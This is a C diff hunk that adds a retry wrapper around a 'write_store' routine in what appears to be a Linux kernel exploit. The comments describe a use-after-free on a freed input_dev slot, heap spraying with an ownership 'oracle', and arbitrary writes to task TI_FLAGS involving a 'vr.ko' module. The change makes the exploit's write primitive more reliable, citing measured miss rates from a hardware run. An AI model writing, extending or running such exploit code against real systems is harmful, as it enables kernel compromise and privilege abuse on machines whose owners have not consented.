@@ -569,3 +569,25 @@ int write_store(unsigned long long target, int syn_zero, int spray_count)
     uaf_disarm();
     return 0;
 }
+
+/*
+ * Store with retry.
+ *
+ * Every attempt still goes through the oracle: uaf_arm() refuses to fire unless
+ * the spray is proven to own the freed input_dev slot, so a retry can never
+ * turn into a blind write.  A miss is normal (measured: 1 of 10 stores in one
+ * hardware run), and for the vr stores a miss is not cosmetic -- task+TI_FLAGS
+ * is the work bit and tag A, so dropping it leaves vr.ko able to reap the child.
+ */
+int write_store_retry(unsigned long long target, int syn_zero, int spray,
+                      const char *what)
+{
+    for (int attempt = 1; attempt <= STORE_ATTEMPTS; attempt++) {
+        if (write_store(target, syn_zero, spray) == 0)
+            return 0;
+        if (attempt < STORE_ATTEMPTS)
+            wlog("[*] store %s miss %d/%d, retrying\n", what, attempt, STORE_ATTEMPTS);
+    }
+    wlog("[!] store %s failed after %d attempts\n", what, STORE_ATTEMPTS);
+    return -1;
+}
